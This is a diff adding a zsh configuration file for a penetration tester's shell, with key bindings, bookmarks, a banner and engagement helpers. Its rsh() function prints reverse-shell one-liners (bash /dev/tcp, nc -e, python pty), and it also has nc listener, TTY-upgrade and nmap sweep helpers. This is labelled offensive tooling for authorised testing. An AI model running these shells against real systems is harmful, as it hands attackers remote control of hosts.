@@ -1,0 +1,325 @@
+# ─────────────────────────────────────────────────────────────────────────────
+#  Operator terminal — .zshrc (pentest operator shell)
+#  Banner + system art on launch, Starship prompt, engagement/target helpers,
+#  and offensive-tooling aliases. Source this from ~/.zshrc or symlink it.
+# ─────────────────────────────────────────────────────────────────────────────
+
+# ── Machine-local overrides (git-ignored) ───────────────────────────────────
+#  Per-machine settings go in ~/.config/terminal/local.zsh — e.g.
+#     export OPS="$HOME/ops"           # where your engagements / tools live
+#     export TERM_BANNER="YourName"    # figlet banner text shown on launch
+#  Sourced FIRST so it overrides anything below. See zsh/local.zsh.example.
+[ -f "$HOME/.config/terminal/local.zsh" ] && source "$HOME/.config/terminal/local.zsh"
+
+# ── History ──────────────────────────────────────────────────────────────────
+HISTFILE=~/.zsh_history
+HISTSIZE=100000
+SAVEHIST=100000
+setopt SHARE_HISTORY HIST_IGNORE_ALL_DUPS HIST_IGNORE_SPACE HIST_REDUCE_BLANKS
+setopt INC_APPEND_HISTORY EXTENDED_HISTORY
+setopt AUTO_CD AUTO_PUSHD PUSHD_IGNORE_DUPS INTERACTIVE_COMMENTS
+
+# ── Completion ───────────────────────────────────────────────────────────────
+autoload -Uz compinit && compinit -d ~/.cache/zcompdump
+zstyle ':completion:*' menu select
+zstyle ':completion:*' matcher-list 'm:{a-zA-Z}={A-Za-z}'   # case-insensitive
+zstyle ':completion:*' list-colors "${(s.:.)LS_COLORS}"
+
+# ── Key bindings — make word-jump / Home / End / Delete behave ───────────────
+bindkey -e   # emacs keymap: Ctrl+A start, Ctrl+E end, Ctrl+W del-word, Alt+B/F word-jump
+bindkey '^[[1;5D' backward-word      # Ctrl+Left   → jump word left
+bindkey '^[[1;5C' forward-word       # Ctrl+Right  → jump word right
+bindkey '^[[1;3D' backward-word      # Alt+Left    (same, some keyboards)
+bindkey '^[[1;3C' forward-word       # Alt+Right
+bindkey '^[[H'    beginning-of-line  # Home        → start of line
+bindkey '^[[F'    end-of-line        # End         → end of line
+bindkey '^[OH'    beginning-of-line  # Home (application-cursor mode)
+bindkey '^[OF'    end-of-line        # End  (application-cursor mode)
+bindkey '^[[1~'   beginning-of-line  # Home (alt encoding)
+bindkey '^[[4~'   end-of-line        # End  (alt encoding)
+bindkey '^[[3~'   delete-char        # Delete
+bindkey '^[[3;5~' kill-word          # Ctrl+Delete → delete word forward
+bindkey '^H'      backward-kill-word # Ctrl+Backspace → delete word back
+
+# ── Plugins (install via install.sh) ─────────────────────────────────────────
+ZPLUG=~/.zsh/plugins
+[ -f "$ZPLUG/zsh-autosuggestions/zsh-autosuggestions.zsh" ] && \
+  source "$ZPLUG/zsh-autosuggestions/zsh-autosuggestions.zsh"
+[ -f "$ZPLUG/zsh-syntax-highlighting/zsh-syntax-highlighting.zsh" ] && \
+  source "$ZPLUG/zsh-syntax-highlighting/zsh-syntax-highlighting.zsh"   # keep last
+
+# ── Operator workspace ───────────────────────────────────────────────────────
+#  Base dir for engagements + the optional tool-layer env. Defaults to $HOME;
+#  point it elsewhere by setting OPS in ~/.config/terminal/local.zsh.
+export OPS="${OPS:-$HOME}"
+export ENGAGEMENTS="$OPS/engagements"
+
+# ─────────────────────────────────────────────────────────────────────────────
+#  Operator helpers
+# ─────────────────────────────────────────────────────────────────────────────
+
+# target <ip|host>  → export TARGET (shows 💀 in the prompt). No arg = show/clear.
+target() {
+  if [ -z "$1" ]; then
+    [ -n "$TARGET" ] && echo "🎯 TARGET=$TARGET" || echo "no target set"
+    return
+  fi
+  if [ "$1" = "-c" ] || [ "$1" = "clear" ]; then unset TARGET; echo "target cleared"; return; fi
+  export TARGET="$1"
+  echo "💀 TARGET=$TARGET"
+}
+
+# eng [name]  → cd into an engagement (tab-completes names); no arg lists them.
+eng() {
+  if [ -z "$1" ]; then ls -1 "$ENGAGEMENTS" 2>/dev/null | grep -vE '^(_template|README.md)$'; return; fi
+  cd "$ENGAGEMENTS/$1" 2>/dev/null && { echo "🎯 $1"; ls scope/ 2>/dev/null; } || echo "no engagement '$1'"
+}
+_eng() { compadd $(ls -1 "$ENGAGEMENTS" 2>/dev/null | grep -vE '^(_template|README.md)$'); }
+compdef _eng eng
+
+# vpnip  → current tun0 address (the prompt shows it too)
+vpnip() { ip -4 -o addr show tun0 2>/dev/null | awk '{print $4}' | cut -d/ -f1 || echo "tun0 down"; }
+
+# myip   → external IP (only run when you intend to leak your real source)
+myip() { curl -s https://ifconfig.me; echo; }
+
+# ports <ip>  → fast top-port sweep helper (requires nmap; check scope first!)
+ports() { [ -z "$1" ] && { echo "usage: ports <ip>"; return 1; }; nmap -T4 -F -Pn "$1"; }
+
+# serve [port]  → quick HTTP server in CWD for file transfer (default 8000)
+serve() { python3 -m http.server "${1:-8000}"; }
+
+# rsh <lhost> <lport>  → print a reverse-shell one-liner cheat block
+rsh() {
+  local h="${1:-$(vpnip)}" p="${2:-4444}"
+  echo "bash:    bash -i >& /dev/tcp/$h/$p 0>&1"
+  echo "nc:      nc -e /bin/bash $h $p"
+  echo "python:  python3 -c 'import socket,os,pty;s=socket.socket();s.connect((\"$h\",$p));[os.dup2(s.fileno(),f)for f in(0,1,2)];pty.spawn(\"/bin/bash\")'"
+  echo "listen:  nc -lvnp $p   |   rlwrap nc -lvnp $p"
+}
+
+# listen [port]  → start a reverse-shell listener (rlwrap if available)
+listen() {
+  local p="${1:-4444}"
+  echo "🎧 listening on $p …"
+  command -v rlwrap >/dev/null && rlwrap nc -lvnp "$p" || nc -lvnp "$p"
+}
+
+# ttyup  → cheat block to upgrade a dumb shell to a full interactive TTY
+ttyup() {
+  cat <<'EOF'
+1) python3 -c 'import pty;pty.spawn("/bin/bash")'   # (or python / script -qc /bin/bash /dev/null)
+2) Ctrl-Z                                            # background it
+3) stty raw -echo; fg                                # on YOUR box, then Enter twice
+4) export TERM=xterm-256color; stty rows 50 cols 200 # match your window (see: stty size)
+EOF
+}
+
+# b64 enc|dec <string>   → quick base64 (no trailing newline issues)
+b64() {
+  case "$1" in
+    enc) printf '%s' "$2" | base64 -w0; echo ;;
+    dec) printf '%s' "$2" | base64 -d;  echo ;;
+    *)   echo "usage: b64 enc|dec <string>" ;;
+  esac
+}
+
+# urlenc <string> / urldec <string>  → URL-encode / -decode
+urlenc() { python3 -c 'import sys,urllib.parse as u;print(u.quote(sys.argv[1]))' "$1"; }
+urldec() { python3 -c 'import sys,urllib.parse as u;print(u.unquote(sys.argv[1]))' "$1"; }
+
+# conf [name]  → show where the terminal config files live (no arg), or open one
+#   in $EDITOR (e.g. `conf wezterm`). They're symlinks → edits land in the repo.
+typeset -gA TERM_CONFIGS=(
+  zsh        "$HOME/.zshrc"
+  wezterm    "$HOME/.config/wezterm/wezterm.lua"
+  starship   "$HOME/.config/starship.toml"
+  tmux       "$HOME/.tmux.conf"
+  fastfetch  "$HOME/.config/fastfetch/config.jsonc"
+  logo       "$HOME/.config/fastfetch/logo.txt"
+)
+conf() {
+  local ed="${EDITOR:-${VISUAL:-nano}}" k p real
+  local c=$'\e[0;36m' g=$'\e[1;32m' r=$'\e[0m'
+  if [ -z "$1" ]; then
+    printf "%sterminal config files%s  ·  edit with: %sconf <name>%s\n" "$g" "$r" "$c" "$r"
+    for k in ${(ok)TERM_CONFIGS}; do
+      p="${TERM_CONFIGS[$k]}"
+      real="$(readlink -f "$p" 2>/dev/null)"
+      printf "  %s%-10s%s %s" "$c" "$k" "$r" "${p/#$HOME/~}"
+      [ -n "$real" ] && [ "$real" != "$p" ] && printf "  → %s" "$real"
+      printf "\n"
+    done
+    printf "  %s%-10s%s %s\n" "$c" "dir" "$r" "${TERM_DIR:-the projects/terminal repo}"
+    return
+  fi
+  p="${TERM_CONFIGS[$1]}"
+  [ -z "$p" ] && { echo "unknown config '$1' — run 'conf' to list"; return 1; }
+  "$ed" "$p"
+}
+_conf() { compadd ${(k)TERM_CONFIGS}; }
+compdef _conf conf
+# resolve the repo dir from a symlinked config (for `conf` to show)
+TERM_DIR="$(dirname "$(dirname "$(readlink -f "${HOME}/.config/wezterm/wezterm.lua" 2>/dev/null)")" 2>/dev/null)"
+
+# ── Bookmarks — pin ANY path (dir / file) and jump to it ─────────────────────
+#   mark                  list bookmarks
+#   mark <name>           bookmark the CURRENT directory as <name>
+#   mark <name> <path>    bookmark a specific path
+#   mark -d <name>        delete a bookmark
+#   to <name>             cd into it (dir) or open it ($EDITOR, if a file)
+#   Stored in a plain file, so additions persist across sessions.
+BOOKMARKS_FILE="${BOOKMARKS_FILE:-$HOME/.config/terminal/bookmarks}"
+_bm_load() {   # load file → assoc array BM
+  typeset -gA BM=()
+  [ -f "$BOOKMARKS_FILE" ] || return
+  local name bpath        # NB: 'path' is reserved in zsh (tied to $PATH) — don't use it
+  while IFS=$'\t' read -r name bpath; do [ -n "$name" ] && BM[$name]="$bpath"; done < "$BOOKMARKS_FILE"
+}
+_bm_save() {   # assoc array BM → file (sorted by name)
+  mkdir -p "${BOOKMARKS_FILE:h}"; : > "$BOOKMARKS_FILE"
+  local k; for k in ${(ok)BM}; do printf '%s\t%s\n' "$k" "${BM[$k]}" >> "$BOOKMARKS_FILE"; done
+}
+mark() {
+  _bm_load
+  local c=$'\e[0;36m' g=$'\e[1;32m' r=$'\e[0m' k name bpath  # not 'path' (reserved)
+  case "$1" in
+    "" )
+      (( ${#BM} )) || { echo "no bookmarks yet — add one:  mark <name> [path]"; return; }
+      printf "%sbookmarks%s  ·  %sto <name>%s | mark <name> [path] | mark -d <name>\n" "$g" "$r" "$c" "$r"
+      for k in ${(ok)BM}; do printf "  %s%-14s%s %s\n" "$c" "$k" "$r" "${BM[$k]/#$HOME/~}"; done ;;
+    -d|rm )
+      [ -z "$2" ] && { echo "usage: mark -d <name>"; return 1; }
+      [ -z "${BM[$2]}" ] && { echo "no bookmark '$2'"; return 1; }
+      unset "BM[$2]"; _bm_save; echo "🗑  removed '$2'" ;;
+    * )
+      name="$1"; bpath="${2:-$PWD}"; bpath="${bpath:A}"   # :A → absolute, resolved
+      BM[$name]="$bpath"; _bm_save; echo "📌 $name → ${bpath/#$HOME/~}" ;;
+  esac
+}
+to() {
+  [ -z "$1" ] && { mark; return; }
+  _bm_load
+  local bpath="${BM[$1]}"   # not 'path' (reserved in zsh, tied to $PATH)
+  [ -z "$bpath" ] && { echo "no bookmark '$1' — run 'mark' to list"; return 1; }
+  if   [ -d "$bpath" ]; then cd "$bpath"
+  elif [ -f "$bpath" ]; then "${EDITOR:-${VISUAL:-nano}}" "$bpath"
+  else echo "path no longer exists: $bpath"; return 1; fi
+}
+_marks() { _bm_load; compadd ${(k)BM}; }
+compdef _marks to; compdef _marks mark
+
+# ─────────────────────────────────────────────────────────────────────────────
+#  ops  → list every operator helper available in this shell
+#  Add a new helper above, then add ONE line to the matching block below.
+# ─────────────────────────────────────────────────────────────────────────────
+ops() {
+  # With a search term + navi installed → fuzzy-search the runnable cheats.
+  # No arg → the instant static list below (always works, zero deps).
+  # --print + print -z inserts the resolved command on your prompt (editable +
+  # lands in history), like Ctrl-G — instead of executing it with no history.
+  if [ -n "$1" ] && command -v navi >/dev/null; then
+    local _c; _c=$(navi --query "$*" --print) || return
+    [ -n "$_c" ] && print -z "$_c"; return
+  fi
+  local g=$'\e[1;32m' d=$'\e[0;90m' c=$'\e[0;36m' r=$'\e[0m'
+  printf "%s┌─ operator helpers ───────────────────────────────────────────%s\n" "$g" "$r"
+  printf "%s│ engagement%s\n" "$g" "$r"
+  printf "  %starget%s <ip>        set \$TARGET (💀 in prompt); 'target -c' clears\n" "$c" "$r"
+  printf "  %seng%s [name]        cd into engagements/<name>/ (no arg = list)\n" "$c" "$r"
+  printf "%s│ network / shells%s\n" "$g" "$r"
+  printf "  %svpnip%s             current tun0 IP\n" "$c" "$r"
+  printf "  %smyip%s              external IP %s(leaks your real source — careful)%s\n" "$c" "$r" "$d" "$r"
+  printf "  %sports%s <ip>        fast nmap top-port sweep %s(scope first)%s\n" "$c" "$r" "$d" "$r"
+  printf "  %srsh%s [lhost] [lp]  print reverse-shell one-liners (defaults to tun0)\n" "$c" "$r"
+  printf "  %slisten%s [port]     start a nc listener (rlwrap if present)\n" "$c" "$r"
+  printf "  %sttyup%s             upgrade a dumb shell to a full TTY (cheat)\n" "$c" "$r"
+  printf "  %sserve%s [port]      HTTP server in CWD for file transfer\n" "$c" "$r"
+  printf "%s│ encode / decode%s\n" "$g" "$r"
+  printf "  %sb64%s enc|dec <s>   base64\n" "$c" "$r"
+  printf "  %surlenc%s/%surldec%s <s> URL encode / decode\n" "$c" "$r" "$c" "$r"
+  printf "%s│ paths / config / misc%s\n" "$g" "$r"
+  printf "  %smark%s <name> [path] pin a path (no path = current dir); 'mark' lists\n" "$c" "$r"
+  printf "  %sto%s <name>         jump to a bookmark (cd dir / open file)\n" "$c" "$r"
+  printf "  %sconf%s [name]       show config-file paths, or open one in \$EDITOR\n" "$c" "$r"
+  printf "  %swt%s [args]         launch a detached WezTerm window\n" "$c" "$r"
+  printf "%s└──────────────────────────────────────────────────────────────%s\n" "$g" "$r"
+  printf "%s  search runnable cheats: %sops <term>%s  ·  %sCtrl-G%s anywhere (navi)%s\n" "$d" "$c" "$d" "$c" "$d" "$r"
+}
+
+# wt [args]  → launch a NEW WezTerm window detached from this shell, so closing
+#              this terminal (or GNOME Terminal) does NOT kill it.
+wt() { setsid -f wezterm start "$@" >/dev/null 2>&1; }
+
+# ── Aliases ──────────────────────────────────────────────────────────────────
+alias ll='ls -lah --color=auto'
+alias la='ls -A --color=auto'
+alias ls='ls --color=auto'
+alias grep='grep --color=auto'
+alias ..='cd ..'
+alias ...='cd ../..'
+alias ip='ip -c'                       # colorized ip
+alias ports-listen='ss -tulpn'
+alias myip6='curl -s https://ifconfig.me; echo'
+alias nse='ls /usr/share/nmap/scripts/ | grep'   # find nmap scripts
+alias seclists='ls /usr/share/seclists 2>/dev/null'
+# safer defaults
+alias rm='rm -i'
+alias cp='cp -i'
+alias mv='mv -i'
+
+# fastfetch alias if installed under the old name
+command -v fastfetch >/dev/null || alias fastfetch='neofetch'
+
+# ─────────────────────────────────────────────────────────────────────────────
+#  Launch visuals — banner + system art (interactive shells only)
+# ─────────────────────────────────────────────────────────────────────────────
+if [[ $- == *i* ]]; then
+  # Matrix-style green banner (dark→bright green stripes, no rainbow)
+  if command -v figlet >/dev/null; then
+    figlet -f slant "${TERM_BANNER:-Operator}" | awk 'BEGIN{split("22 28 34 40 46",g)}
+      {printf "\033[1;38;5;%sm%s\033[0m\n", g[((NR-1)%5)+1], $0}'
+  fi
+  command -v fastfetch >/dev/null && fastfetch
+fi
+
+# ── navi — searchable, runnable cheatsheets (Ctrl-G to summon) ───────────────
+#   • Ctrl-G          → fuzzy cheat picker; inserts the chosen command on the line
+#   • ops <term>      → same search, pre-filtered (see ops())
+#   Cheats live in projects/terminal/navi/*.cheat (symlinked below).
+export NAVI_PATH="$HOME/.config/terminal/navi:$HOME/.local/share/navi/cheats"
+command -v navi >/dev/null && eval "$(navi widget zsh)"
+
+# cheats [topic]  → pick one of your cheat *sheets*, then browse just that sheet.
+#   `cheats`        list your sheets, pick one (fzf), open navi filtered to it
+#   `cheats pivot`  jump straight into the pivot sheet
+# Each sheet's tag = its filename (core/recon/ad/pivot/utils); navi --tag-rules
+# narrows the picker to that one file.
+# Uses --print + `print -z` to INSERT the resolved command on your prompt (like
+# Ctrl-G) instead of executing it — so you can review/edit it AND it lands in
+# shell history. Just press Enter to run.
+cheats() {
+  command -v navi >/dev/null || { echo "navi not installed"; return 1; }
+  local dir="$HOME/.config/terminal/navi" topic="$1" cmd
+  if [ -z "$topic" ]; then
+    topic=$(ls "$dir"/*.cheat 2>/dev/null | xargs -n1 basename | sed 's/\.cheat$//' \
+            | fzf --prompt='cheatsheet> ' --height=40% --reverse) || return
+  fi
+  [ -n "$topic" ] || return
+  cmd=$(navi --tag-rules "$topic" --print) || return
+  [ -n "$cmd" ] && print -z "$cmd"   # push onto the edit buffer → editable + history
+}
+
+# ── Prompt ───────────────────────────────────────────────────────────────────
+export STARSHIP_CONFIG="$HOME/.config/starship.toml"
+command -v starship >/dev/null && eval "$(starship init zsh)"
+
+# ── Optional: auto-start WezTerm's mux not needed; for tmux/zellij uncomment ──
+# command -v zellij >/dev/null && [ -z "$ZELLIJ" ] && [ -z "$TMUX" ] && eval "$(zellij setup --generate-auto-start zsh)"
+
+# >>> optional tool-layer env >>>  (loads $OPS/tools/.env if present; no-op otherwise)
+# If you keep a workspace at $OPS with a tools/.env that exports PATH additions
+# or tool env, this sources it so those tools become invocable here (and MCP
+# servers launched from this shell inherit them). Safe to re-source.
+[ -f "$OPS/tools/.env" ] && { set -a; . "$OPS/tools/.env"; set +a; }
+# <<< optional tool-layer env <<<
